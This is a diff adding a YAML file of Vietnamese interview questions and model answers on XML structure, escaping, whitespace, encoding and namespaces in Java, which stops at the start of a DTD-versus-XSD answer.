@@ -1,0 +1,1391 @@
+interviewQuestion:
+  - groupID: 1
+    groupName: "Cấu trúc tài liệu XML, ký tự đặc biệt và mã hóa"
+    questions:
+      - index: 0
+        question: "Bạn sẽ mô tả cấu trúc cơ bản của một tài liệu XML hợp lệ và phân biệt well-formed với schema-valid như thế nào?"
+        knowledge: "Phân biệt hai mức độ hợp lệ của tài liệu XML: tài liệu well-formed tuân thủ quy tắc cú pháp XML (một phần tử gốc duy nhất, thẻ đóng mở khớp lồng nhau, thuộc tính đặt trong nháy và thoát ký tự đặc biệt); tài liệu valid ngoài well-formed còn phải tuân thủ ràng buộc kiểu dữ liệu, cấu trúc và thứ tự khai báo trong XSD/DTD."
+        answer: |
+          **1. Trả lời trực diện**
+          Một tài liệu XML cơ bản gồm phần khai báo prolog (`<?xml ...?>`) và đúng một phần tử gốc chứa cây phần tử con; trong đó **well-formed** là đúng cú pháp XML cơ bản, còn **schema-valid** là vừa well-formed vừa tuân thủ cấu trúc, kiểu dữ liệu và thứ tự định nghĩa trong XSD/DTD.
+
+          **2. Bảng phân biệt Well-Formed vs Schema-Valid**
+          | Tiêu chí | Well-Formed (Hợp cú pháp) | Schema-Valid (Hợp lược đồ) |
+          | :--- | :--- | :--- |
+          | **Điều kiện** | Có đúng 1 root element, thẻ đóng mở khớp lồng nhau, thuộc tính bọc nháy, escape `&lt;`, `&amp;` | Bắt buộc phải well-formed **trước**, cộng thêm khớp cấu trúc/kiểu dữ liệu/ràng buộc XSD hoặc DTD |
+          | **Bộ kiểm tra** | Mọi parser XML (DOM, SAX, StAX) đều kiểm tra tự động | Cần gắn thêm `SchemaFactory` / `Validator` với XSD |
+          | **Ví dụ lỗi** | Thiếu thẻ đóng `</order>`, trùng tên thuộc tính | Đủ thẻ đóng nhưng `<amount>abc</amount>` sai kiểu `xs:decimal` hoặc sai thứ tự thẻ |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <?xml version="1.0" encoding="UTF-8"?>
+          <order id="ORD-101">
+            <amount>150000</amount>
+          </order>
+          <!-- Đổi <amount>abc</amount>: vẫn Well-Formed nhưng KHÔNG Schema-Valid nếu XSD yêu cầu xs:decimal -->
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Thứ tự kiểm tra:** Không thể có tài liệu "valid nhưng không well-formed" — nếu sai cú pháp XML, parser sẽ ném `SAXParseException` ngay lập tức trước khi đối chiếu XSD.
+          - **Thẻ phân biệt hoa thường:** XML phân biệt chữ hoa/thường (`<Order>` khác `<order>`), nên lệch một ký tự hoa/thường ở thẻ đóng cũng làm mất tính well-formed.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi thiết kế XML trao đổi dữ liệu, bạn sẽ lựa chọn phần tử hay thuộc tính để biểu diễn một thông tin dựa trên tiêu chí nào?"
+        knowledge: "Tiêu chí thiết kế mô hình dữ liệu XML giữa phần tử (element) và thuộc tính (attribute): phần tử phù hợp cho dữ liệu có cấu trúc con, giá trị lặp lại nhiều lần, thứ tự có ý nghĩa hoặc văn bản dài/đa dòng; thuộc tính phù hợp cho siêu dữ liệu đơn trị, ngắn gọn, không thứ tự gắn liền với phần tử (như `id`, `version`, `currency`)."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta dùng **phần tử (element)** cho dữ liệu nghiệp vụ chính, dữ liệu có cấu trúc lồng nhau, lặp lại nhiều lần hoặc văn bản dài; và dùng **thuộc tính (attribute)** cho siêu dữ liệu ngắn gọn, đơn trị và không mang thứ tự (như `id`, `currency`, `version`).
+
+          **2. Bảng tiêu chí lựa chọn Element vs Attribute**
+          | Tiêu chí | Chọn Element (`<tag>...</tag>`) | Chọn Attribute (`attr="..."`) |
+          | :--- | :--- | :--- |
+          | **Cấu trúc & Mở rộng** | Có thể chứa phần tử con, dễ mở rộng thêm trường con sau này | Chỉ chứa 1 giá trị chuỗi/nguyên thủy, không lồng con được |
+          | **Tính lặp & Thứ tự** | Cho phép lặp nhiều lần (`<item>...</item>`) và giữ thứ tự | Mỗi tên thuộc tính chỉ xuất hiện **tối đa 1 lần** trên 1 thẻ, không có thứ tự |
+          | **Văn bản & Khoảng trắng** | Giữ nguyên xuống dòng, dùng được CDATA cho văn bản dài | Parser chuẩn hóa xuống dòng thành dấu cách, khó đọc khi dài |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <invoice id="INV-2026-01" currency="VND"> <!-- Siêu dữ liệu đơn trị đặt ở attribute -->
+            <customerName>Công ty Minh Anh</customerName> <!-- Dữ liệu nghiệp vụ đặt ở element -->
+            <items>
+              <item sku="SKU-1">...</item> <!-- Danh sách lặp bắt buộc dùng element -->
+            </items>
+          </invoice>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy khó tiến hóa khi chọn Attribute quá tay:** Nếu ban đầu đặt `address="123 Lê Lợi"` vào thuộc tính, sau này muốn tách thành `street`, `city`, `postalCode` thì bắt buộc phải phá vỡ cấu trúc đổi sang element; do đó hễ nghi ngờ dữ liệu có thể phát triển thành cấu trúc con, hãy chọn element.
+          - **Hạn chế của Attribute với Namespace:** Thuộc tính không tiền tố không kế thừa default namespace (`xmlns="..."`), dễ gây nhầm lẫn khi đối chiếu XSD/XPath.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt phần tử gốc, phần tử con, nội dung văn bản và thuộc tính trong một tài liệu có cấu trúc lồng nhau ra sao?"
+        knowledge: "Mô hình phân cấp cây của tài liệu XML (XML Information Set / DOM nodes): chỉ có một phần tử gốc bao trùm toàn tài liệu, các phần tử con tạo quan hệ cha–con có thứ tự, thuộc tính là cặp khóa–giá trị duy nhất theo tên nằm trong thẻ mở của phần tử, còn nút văn bản chứa chuỗi ký tự bên trong phần tử."
+        answer: |
+          **1. Trả lời trực diện**
+          Theo mô hình cây (DOM / XML Infoset), mỗi tài liệu XML có **duy nhất một phần tử gốc (Root Element)** làm đỉnh bao trùm; bên dưới là các **phần tử con (Element Node)** phân cấp theo thứ tự, mỗi phần tử có thể gắn cặp **thuộc tính (Attribute)** ở thẻ mở và chứa **nút văn bản (Text Node)** bên trong.
+
+          **2. Vai trò từng thành phần trong cây lồng nhau**
+          - **Phần tử gốc (Root Element):** Đỉnh duy nhất chứa toàn bộ nội dung tài liệu (nếu có hai thẻ cấp cao nhất ngang hàng sẽ không well-formed).
+          - **Phần tử con (Child Element):** Nút phân cấp tạo quan hệ cha–con–anh em có thứ tự rõ ràng.
+          - **Thuộc tính (Attribute):** Cặp `tên="giá trị"` nằm trong thẻ mở, gắn bổ trợ cho phần tử đó; trong DOM, thuộc tính thuộc về `Element` nhưng **không nằm trong danh sách `getChildNodes()`** của phần tử!
+          - **Nội dung văn bản (Text Node):** Dữ liệu ký tự nằm giữa thẻ mở và thẻ đóng (kể cả khoảng trắng xuống dòng giữa các thẻ con).
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <order id="100">            <!-- Root Element; id="100" là Attribute -->
+            <note>Giao giờ hành chính</note> <!-- Child Element chứa 1 Text Node -->
+          </order>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy DOM `getChildNodes()`:** Khi duyệt `order.getChildNodes()`, lập trình viên hay bị bất ngờ vì phần tử đầu tiên lại là một `Text` node chứa `\n  ` (khoảng trắng thụt đầu dòng trước `<note>`) chứ không phải phần tử `<note>`! Cần lọc `node.getNodeType() == Node.ELEMENT_NODE`.
+          - **Mixed Content:** Một phần tử vừa chứa Text Node vừa chứa Child Element (như `<p>Tổng <b>100k</b> đồng</p>`) phổ biến trong tài liệu văn bản, nhưng nên tránh trong XML trao đổi dữ liệu API vì khó ánh xạ vào DTO/JAXB.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Khi dữ liệu chứa ký tự đặc biệt, bạn sẽ xác định trường hợp cần escape và trường hợp có thể dùng CDATA như thế nào?"
+        knowledge: "Quy tắc xử lý năm ký tự dành riêng của XML (`<`, `>`, `&`, `\"`, `'`): dùng thực thể ký tự (`&lt;`, `&amp;`, ...) cho giá trị văn bản và thuộc tính thông thường; chỉ dùng khối `<![CDATA[...]]>` cho văn bản trong phần tử (không dùng được trong thuộc tính) chứa nhiều ký tự đánh dấu và phải xử lý chuỗi `]]>` nếu xuất hiện bên trong."
+        answer: |
+          **1. Trả lời trực diện**
+          Với giá trị thông thường và thuộc tính, ta phải **escape 5 ký tự dành riêng** (`<` $\rightarrow$ `&lt;`, `&` $\rightarrow$ `&amp;`, `>` $\rightarrow$ `&gt;`, `"` $\rightarrow$ `&quot;`, `'` $\rightarrow$ `&apos;`); chỉ dùng **`<![CDATA[...]]>`** cho nội dung phần tử chứa dày đặc ký tự đánh dấu (như đoạn HTML/script/SQL) để giữ nguyên bản gốc dễ đọc.
+
+          **2. Bảng so sánh Escape ký tự vs Khối CDATA**
+          | Tiêu chí | Escape thực thể (`&lt;`, `&amp;`) | Khối `<![CDATA[ ... ]]>` |
+          | :--- | :--- | :--- |
+          | **Dùng trong Attribute (`attr="..."`)** | **Có** (bắt buộc với `&`, `<` và dấu nháy bao ngoài) | **Không** (XML cấm CDATA bên trong thuộc tính) |
+          | **Dùng trong Element** | Có, phù hợp dữ liệu ngắn có vài ký tự `&` hoặc `<` | Rất tiện cho đoạn HTML, mã nguồn, biểu thức toán nhiều `<`, `>`, `&` |
+          | **Giới hạn cần xử lý** | Phải thoát `&` thành `&amp;` trước khi thoát ký tự khác | Không chứa được chuỗi `]]>` bên trong (phải tách thành `]]]]><![CDATA[>`) |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <rule operator="&lt;="> <!-- Bắt buộc escape trong attribute -->
+            <formula><![CDATA[a < b && c > 0]]></formula> <!-- CDATA giữ nguyên dấu < và && -->
+          </rule>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lưu ý bảo mật & ghi tự động:** Khi ghi XML bằng `XMLStreamWriter` hay JAXB, thư viện tự động escape đúng 5 ký tự chuẩn nên **không cần tự tay bọc CDATA** và tuyệt đối không nối chuỗi thủ công dễ gây XML Injection.
+          - **Bẫy chuỗi `]]>` lồng trong CDATA:** Nếu nội dung người dùng nhập vào có sẵn `]]>` mà app tự bọc `<![CDATA[` + input + `]]>`, kẻ xấu có thể thoát khỏi khối CDATA để chèn thẻ XML giả!
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ phân tích ảnh hưởng của khoảng trắng và xuống dòng đối với các kiểu nội dung XML khác nhau ra sao?"
+        knowledge: "Ngữ nghĩa khoảng trắng (whitespace) trong XML: khoảng trắng định dạng giữa các thẻ (ignorable whitespace trong element-only content khi có schema) khác với khoảng trắng có ý nghĩa trong dữ liệu văn bản (`mixed content` hoặc chuỗi giá trị), cùng chuẩn hóa xuống dòng (`\\r\\n` thành `\\n` khi parser đọc) và thuộc tính `xml:space=\"preserve\"`."
+        answer: |
+          **1. Trả lời trực diện**
+          Trong XML, khoảng trắng không bị bỏ qua mặc định: khoảng trắng thụt lề giữa các thẻ con có thể là *ignorable whitespace* (nếu có XSD/DTD khai báo chỉ chứa element), nhưng khoảng trắng bên trong giá trị dữ liệu hoặc *mixed content* luôn có ý nghĩa và được giữ lại, đồng thời parser luôn chuẩn hóa `\r\n` thành `\n`.
+
+          **2. Cơ chế xử lý khoảng trắng theo ngữ cảnh**
+          - **Element-only content (có XSD/DTD):** Khoảng trắng/xuống dòng giữa `<order>` và `<item>` là khoảng trắng trình bày (*ignorable whitespace*) có thể bỏ qua khi bật `setIgnoringElementContentWhitespace(true)` trên DOM.
+          - **Data / Text content & `mixed content`:** Mọi dấu cách và tab bên trong `<name>  An  </name>` đều là dữ liệu thật (trừ khi kiểu dữ liệu XSD như `xs:token` chuẩn hóa khoảng trắng lúc validate, nhưng DOM/SAX vẫn đọc chuỗi gốc nếu không cấu hình đặc biệt).
+          - **Chuẩn hóa xuống dòng & Thuộc tính `xml:space`:** Parser XML tự đổi `\r\n` (Windows) và `\r` thành `\n` khi đọc; thuộc tính `xml:space="preserve"` báo hiệu cho ứng dụng/XSLT phải giữ nguyên mọi khoảng trắng bên trong phần tử đó.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <message xml:space="preserve">  Dòng 1
+            Dòng 2 (giữ nguyên thụt đầu dòng)</message>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy so sánh hai file XML bằng chuỗi (`String.equals`):** Một file định dạng pretty-print (có thụt lề `\n  `) và một file nén một dòng có nội dung dữ liệu giống hệt nhau nhưng so sánh chuỗi thô sẽ khác nhau — khi test nên chuẩn hóa/bỏ qua khoảng trắng định dạng hoặc dùng thư viện như XMLUnit.
+          - **Chú ý khi ký số XML (XML Signature):** Khoảng trắng/xuống dòng thay đổi dù 1 dấu cách cũng làm sai giá trị băm chữ ký số nếu không qua bước chuẩn hóa XML Canonicalization (C14N).
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ kiểm tra khai báo encoding và xử lý nguy cơ ký tự tiếng Việt bị sai khi đọc ghi XML bằng Java như thế nào?"
+        knowledge: "Mối liên hệ giữa khai báo `<?xml version=\"1.0\" encoding=\"UTF-8\"?>`, byte thực tế của tệp (và BOM nếu có) với luồng đọc/ghi trong Java: truyền `InputStream`/`OutputStream` trực tiếp để parser XML tự đọc đúng encoding theo đặc tả XML thay vì bọc `Reader`/`Writer` dùng charset mặc định của hệ điều hành gây lỗi mojibake tiếng Việt."
+        answer: |
+          **1. Trả lời trực diện**
+          Để không bị lỗi font tiếng Việt (*mojibake*) khi đọc ghi XML trong Java, ta phải **truyền trực tiếp `InputStream`/`OutputStream` (luồng byte)** cho parser/writer tự xử lý theo khai báo `encoding="UTF-8"` trong prolog XML, tránh bọc `FileReader`/`FileWriter` vốn lệ thuộc charset mặc định của hệ điều hành.
+
+          **2. Nguyên nhân sai encoding & cách xử lý đúng**
+          - **Khớp giữa Prolog và Byte thực tế:** Dòng đầu `<?xml version="1.0" encoding="UTF-8"?>` phải khớp với bộ mã UTF-8 thực tế của dãy byte; nếu tệp thực chất lưu theo `Windows-1258` hay `ISO-8859-1` nhưng khai báo UTF-8, parser sẽ lỗi `MalformedByteSequenceException` hoặc ra ký tự rác.
+          - **Tại sao ưu tiên `InputStream` thay vì `Reader`?** Theo đặc tả XML, parser đọc vài byte đầu (và BOM) để tự xác định encoding trong `<?xml ... encoding="..."?>`. Nếu bạn tạo `new InputStreamReader(in)` (quên chỉ định `StandardCharsets.UTF_8`), Java dùng charset hệ điều hành (như `Cp1252` trên Windows cũ) làm hỏng byte tiếng Việt trước khi tới parser XML!
+          - **Khi ghi XML:** Luôn khởi tạo `XMLStreamWriter` / `Transformer` với `OutputStream` + `UTF-8` tường minh (`factory.createXMLStreamWriter(out, "UTF-8")`) và ghi `writeStartDocument("UTF-8", "1.0")`.
+
+          **3. Ví dụ minh họa**
+          ```java
+          // ĐÚNG: Dùng InputStream để parser tự đọc encoding chuẩn từ prolog XML
+          try (InputStream in = Files.newInputStream(xmlPath)) {
+              Document doc = documentBuilder.parse(in);
+          }
+          // SAI: new FileReader("data.xml") ở các máy không mặc định UTF-8 sẽ làm sai tiếng Việt
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy UTF-8 BOM (`0xEF 0xBB 0xBF`):** Một số hệ thống xuất XML từ Windows/.NET có kèm 3 byte BOM đầu file; hầu hết parser chuẩn (`DocumentBuilder`, `XMLInputFactory`) xử lý được khi đọc qua `InputStream`, nhưng nếu tự đọc bằng `Reader` thủ công có thể gặp lỗi `Content is not allowed in prolog`.
+          - **Khác biệt `InputSource` với `StringReader`:** Khi đọc chuỗi `String` tiếng Việt đã nằm sẵn trên RAM (`new StringReader(xmlStr)`), dữ liệu đã là UTF-16 Java `char` nên không phụ thuộc byte encoding nữa, nhưng cần cẩn thận nếu prolog bên trong chuỗi đó ghi khác UTF-8.
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
+    groupName: "XML Namespace và xử lý tiền tố"
+    questions:
+      - index: 0
+        question: "Vì sao XML namespace dùng URI định danh và bạn sẽ phân biệt URI đó với địa chỉ cần truy cập qua mạng ra sao?"
+        knowledge: "Bản chất URI trong XML Namespace (`xmlns` / `xmlns:prefix`): URI đóng vai trò định danh toàn cục duy nhất (nhờ quyền kiểm soát tên miền) để phân biệt từ vựng XML, hoàn toàn không phải URL bắt buộc phải kết nối mạng tải tài nguyên tại runtime khi phân tích cú pháp."
+        answer: |
+          **1. Trả lời trực diện**
+          XML Namespace dùng **URI** (như `http://company.com/ns/order`) chỉ vì tên miền giúp bảo đảm **tính duy nhất toàn cục** mà không cần cơ quan cấp phát trung tâm; URI này đơn thuần là một **chuỗi định danh (identifier)** chứ **không phải địa chỉ mạng (URL) để parser kết nối tải về lúc chạy**.
+
+          **2. Phân biệt Namespace URI vs URL tài nguyên mạng**
+          | Tiêu chí | Namespace URI (`xmlns="..."`) | URL tải tài nguyên (ví dụ `schemaLocation`) |
+          | :--- | :--- | :--- |
+          | **Bản chất** | Chuỗi định danh duy nhất toàn cục (tương tự tên package `com.company...` trong Java) | Địa chỉ mạng thực tế trỏ tới file XSD/tài nguyên |
+          | **Parser có gọi mạng không?** | **Không bao giờ** truy cập mạng chỉ vì thấy `xmlns="http://..."` | Có nguy cơ gọi mạng nếu parser không tắt `ACCESS_EXTERNAL_SCHEMA` |
+          | **So sánh bằng nhau** | So sánh từng ký tự chính xác (`http://...` khác `https://...` dù trỏ cùng web) | Phản hồi HTTP có thể redirect |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <!-- URI này chỉ là tên định danh duy nhất; máy không có Internet vẫn parse và validate bình thường -->
+          <ord:Order xmlns:ord="urn:company:billing:order:v1">
+            <ord:Amount>500000</ord:Amount>
+          </ord:Order>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy hay gặp của người mới:** Thấy `xmlns="http://www.w3.org/2001/XMLSchema"` liền tưởng hệ thống đang gọi ra Internet tới `w3.org` mỗi lần parse XML! Thực tế không có kết nối mạng nào được tạo ra bởi `xmlns`.
+          - **Lưu ý phân biệt chính xác từng ký tự:** Vì so sánh theo chuỗi chính xác (case-sensitive), thêm dấu `/` ở cuối (`.../order/` vs `.../order`) hay đổi `http` sang `https` sẽ biến thành hai namespace hoàn toàn khác nhau và làm hỏng validate XSD/XPath!
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi hai hệ thống dùng phần tử trùng tên, bạn sẽ thiết kế namespace để tránh va chạm ý nghĩa dữ liệu như thế nào?"
+        knowledge: "Cơ chế phân vùng tên gọi (name qualification) trong XML: gắn mỗi miền dữ liệu/hệ thống vào một namespace URI riêng biệt (ví dụ tách namespace vỏ bọc vận chuyển và namespace payload nghiệp vụ), kết hợp `targetNamespace` và `elementFormDefault` trong XSD để phân biệt các phần tử cùng local name."
+        answer: |
+          **1. Trả lời trực diện**
+          Khi hai hệ thống có thẻ trùng tên (ví dụ `<Header>` của khung truyền thông và `<Header>` của hóa đơn, hay `<Name>` của Khách hàng và Sản phẩm), ta đặt mỗi miền vào một **namespace URI tách biệt** kết hợp `targetNamespace` riêng trong XSD để định danh duy nhất cặp `(namespaceURI, localName)`.
+
+          **2. Cơ chế thiết kế phân vùng namespace**
+          - **Tách Namespace theo Miền / Tầng:** Ví dụ vỏ bọc truyền tải (Envelope) dùng `urn:corp:transport:v1`, còn phần thân nghiệp vụ dùng `urn:corp:invoice:v1`.
+          - **Khai báo `targetNamespace` trong XSD:** Mỗi file XSD sở hữu một `targetNamespace` riêng, và đặt `elementFormDefault="qualified"` để mọi phần tử cục bộ cũng mang rõ namespace của miền đó (tránh nhập nhằng với phần tử không namespace).
+          - **Ghép nhiều schema qua `<xs:import>`:** Khi một tài liệu nhúng phần tử của miền khác (như chữ ký số XMLDSig bên trong hóa đơn), dùng `<xs:import namespace="..."/>` thay cho `<xs:include>` (chỉ dùng cho cùng namespace).
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <env:Message xmlns:env="urn:corp:transport:v1" xmlns:inv="urn:corp:invoice:v1">
+            <env:Header><env:MessageId>MSG-99</env:MessageId></env:Header>
+            <inv:Invoice>
+              <inv:Header><inv:InvoiceNo>INV-01</inv:InvoiceNo></inv:Header>
+            </inv:Invoice>
+          </env:Message>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Nhầm `<xs:include>` với `<xs:import>`:** `<xs:include>` chỉ ghép các tệp XSD có **cùng** `targetNamespace` (hoặc không có namespace); khi hai hệ thống dùng hai namespace khác nhau, bắt buộc phải dùng `<xs:import>`.
+          - **Không tạo quá nhiều namespace vụn vặt:** Chỉ tách namespace theo ranh giới miền/chuẩn khác nhau (như Envelope vs Payload vs Digital Signature); trong cùng một tài liệu nghiệp vụ nhỏ, không nên mỗi phần tử con lại gán một namespace riêng gây rườm rà.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ giải thích sự khác nhau giữa namespace mặc định của phần tử và namespace của thuộc tính không có tiền tố ra sao?"
+        knowledge: "Quy tắc phạm vi của namespace mặc định (`xmlns=\"...\"`) trong đặc tả XML Namespaces: namespace mặc định tự động áp dụng cho phần tử khai báo và các phần tử con không có tiền tố, nhưng KHÔNG áp dụng cho thuộc tính không tiền tố (thuộc tính không tiền tố luôn thuộc không có namespace trừ khi gắn tiền tố tường minh)."
+        answer: |
+          **1. Trả lời trực diện**
+          Theo đặc tả XML Namespaces, khai báo mặc định **`xmlns="..."`** tự động áp dụng cho **phần tử hiện tại và các phần tử con không có tiền tố**, nhưng **KHÔNG áp dụng cho thuộc tính không có tiền tố** — mọi thuộc tính không tiền tố luôn thuộc về "không có namespace" (*no namespace*).
+
+          **2. Cơ chế phạm vi (Scope) của Default Namespace**
+          - **Đối với Element:** `<Order xmlns="urn:order"><Item/></Order>` $\rightarrow$ cả `Order` và `Item` đều thuộc namespace `urn:order`. Nếu muốn phần tử con không thuộc namespace nào, phải khai báo `xmlns=""` trên phần tử con đó.
+          - **Đối với Attribute:** Trong `<Order xmlns="urn:order" id="10"/>`, phần tử `Order` có `namespaceURI = "urn:order"`, còn thuộc tính `id` có `namespaceURI = null` (không namespace)! Thuộc tính chỉ có namespace khi được gắn tiền tố tường minh (như `xml:lang` hoặc `ns:id`).
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <Order xmlns="urn:order" xmlns:ext="urn:ext" id="100" ext:source="ERP">
+            <Total>500</Total>
+          </Order>
+          <!-- Order -> urn:order | Total -> urn:order | id -> (không có namespace!) | ext:source -> urn:ext -->
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy viết XSD cho Attribute:** Trong XSD, `elementFormDefault="qualified"` áp dụng cho các phần tử cục bộ, còn `attributeFormDefault` mặc định là `"unqualified"` — nếu vô tình đặt `attributeFormDefault="qualified"`, mọi thuộc tính trên XML buộc phải viết tiền tố `ord:id="100"`, rất dễ gây lỗi tương thích với client!
+          - **Bẫy code Java `getAttributeNS`:** Để lấy thuộc tính `id="100"` không tiền tố trên thẻ có `xmlns="urn:order"`, phải gọi `elem.getAttribute("id")` (hoặc `getAttributeNS(null, "id")`), nếu truyền `"urn:order"` vào `getAttributeNS` sẽ trả về rỗng!
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Khi tài liệu thay tiền tố namespace nhưng giữ URI, bạn sẽ viết mã xử lý sao cho kết quả không bị ảnh hưởng như thế nào?"
+        knowledge: "Nguyên tắc đối chiếu theo cặp `(namespaceURI, localName)` thay vì tên có tiền tố (`qName` như `ns1:Order`): bật `setNamespaceAware(true)` ở DOM/SAX/StAX, truy vấn bằng `getNamespaceURI()` + `getLocalName()` (hoặc `getElementsByTagNameNS`) để mã bất biến trước việc đổi tiền tố (`ns1`, `ns2` hay default namespace)."
+        answer: |
+          **1. Trả lời trực diện**
+          Tiền tố (prefix như `ns1`, `ord`, hay default `xmlns`) chỉ là bí danh cục bộ trong tài liệu và có thể thay đổi tự do giữa các đối tác; để mã Java không bị gãy khi đổi tiền tố, ta luôn **bật nhận biết namespace (`setNamespaceAware(true)`)** và đối chiếu theo cặp **`(namespaceURI, localName)`** thay vì chuỗi `qName` (`"ns1:Order"`).
+
+          **2. Cách xử lý chuẩn theo từng bộ parser Java**
+          - **DOM:** Luôn gọi `dbf.setNamespaceAware(true)` (mặc định là `false`!). Sau đó dùng `doc.getElementsByTagNameNS("urn:order", "Amount")` và `node.getLocalName()` thay cho `getElementsByTagName("ord:Amount")`.
+          - **SAX:** Trong `startElement(uri, localName, qName, attrs)`, kiểm tra `uri` và `localName` thay vì `qName` (khi `SAXParserFactory` đã bật `setNamespaceAware(true)`).
+          - **StAX:** `XMLInputFactory` bật nhận biết namespace mặc định; dùng `reader.getNamespaceURI()` và `reader.getLocalName()` thay cho `getName().toString()` có prefix.
+
+          **3. Ví dụ minh họa**
+          ```java
+          DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+          dbf.setNamespaceAware(true); // BẮT BUỘC: mặc định là false!
+          Document doc = dbf.newDocumentBuilder().parse(xmlStream);
+          // Khớp được cả <ord:Amount>, <ns2:Amount> lẫn <Amount xmlns="urn:order">
+          NodeList nodes = doc.getElementsByTagNameNS("urn:order", "Amount");
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy mặc định `DocumentBuilderFactory` và `SAXParserFactory`:** Cả hai factory này mặc định có `isNamespaceAware() == false`! Khi để `false`, `getLocalName()` trả về **`null`** và `getElementsByTagNameNS` trả về danh sách rỗng!
+          - **Dùng `javax.xml.namespace.QName`:** Trong StAX, so sánh trực tiếp `new QName("urn:order", "Amount").equals(reader.getName())` rất gọn và an toàn hoàn toàn trước việc đổi prefix.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ lựa chọn cách tổ chức nhiều namespace trong tài liệu để vừa dễ đọc vừa tương thích với các hệ thống nhận ra sao?"
+        knowledge: "Thực hành tổ chức khai báo `xmlns` trong tài liệu đa namespace: khai báo tập trung các prefix rõ nghĩa tại phần tử gốc (hoặc ranh giới payload nhúng) để tránh lặp lại rườm rà ở từng thẻ con, đồng bộ với cấu hình `elementFormDefault=\"qualified\"` của XSD và kiểm thử tương thích với các bộ parser đối tác."
+        answer: |
+          **1. Trả lời trực diện**
+          Để tài liệu đa namespace vừa gọn dễ đọc vừa tương thích tốt, ta **khai báo tập trung các prefix rõ nghĩa tại phần tử gốc** (hoặc tại ranh giới payload nhúng độc lập), giữ một cấu hình nhất quán (`elementFormDefault="qualified"` trong XSD) và tránh khai báo lặp lại `xmlns` trên từng thẻ con.
+
+          **2. Các quy tắc thực hành tốt cho tài liệu đa namespace**
+          - **Khai báo tập trung ở gốc:** Đặt `xmlns:env="..."`, `xmlns:inv="..."`, `xmlns:ds="..."` ngay tại root element giúp tài liệu ngắn gọn, không lặp hàng trăm lần `xmlns:ns1` trên mỗi phần tử lặp.
+          - **Đặt prefix có ngữ nghĩa (tránh `ns1`, `ns2` tự sinh nếu không cần):** Prefix ngắn gọn như `inv`, `cmn`, `sig` giúp con người đọc log/debug dễ hiểu hơn hẳn `ns0`, `ns1`.
+          - **Cân nhắc ranh giới payload cần ký số / trích xuất nguyên khối:** Nếu phần `<Invoice>` bên trong sẽ được bóc tách nguyên văn hoặc ký chữ ký số XMLDSig độc lập, hãy khai báo `xmlns:inv="..."` ngay trên thẻ `<inv:Invoice>` để khối con tự đủ ngữ cảnh namespace khi tách ra khỏi vỏ bọc `<env:Envelope>`.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <env:Envelope xmlns:env="urn:corp:env:v1" xmlns:cmn="urn:corp:common:v1">
+            <env:Body>
+              <!-- Payload có thể tách rời hoặc ký số nên khai báo namespace riêng ngay tại biên của nó -->
+              <inv:Invoice xmlns:inv="urn:corp:invoice:v1">
+                <cmn:Currency>VND</cmn:Currency>
+                <inv:Total>1500000</inv:Total>
+              </inv:Invoice>
+            </env:Body>
+          </env:Envelope>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Kiểm tra khả năng tương thích với đối tác cũ:** Một số hệ thống cũ dùng string matching hoặc quên bật `namespaceAware` chỉ hiểu đúng prefix cố định hoặc không hiểu default namespace ở thẻ lồng — cần kiểm thử tài liệu đầu ra với parser thật của đối tác (kể cả khi dùng `NamespacePrefixMapper` trong JAXB để giữ prefix đẹp).
+          - **Tránh gán lại cùng 1 prefix cho 2 URI khác nhau ở các tầng lồng:** Về mặt XML hợp lệ nhưng rất dễ gây rối loạn cho cả người đọc lẫn thư viện XPath/XSLT cũ.
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: "Thiết kế XSD và xác thực cấu trúc XML"
+    questions:
+      - index: 0
+        question: "Bạn sẽ phân biệt vai trò của DTD và XSD đối với kiểm tra cấu trúc cùng các rủi ro bảo mật liên quan như thế nào?"
+        knowledge: "So sánh DTD và XSD (XML Schema Definition): DTD dùng cú pháp cổ điển không hỗ trợ namespace đầy đủ hay kiểu dữ liệu mạnh và cho phép khai báo thực thể dẫn đến lỗ hổng XXE/Billion Laughs; XSD viết bằng XML, hỗ trợ namespace, kiểm tra kiểu dữ liệu phong phú, ràng buộc miền giá trị và an toàn hơn khi tắt DTD ở parser."
+        answer: |
+          **1. Trả lời trực diện**
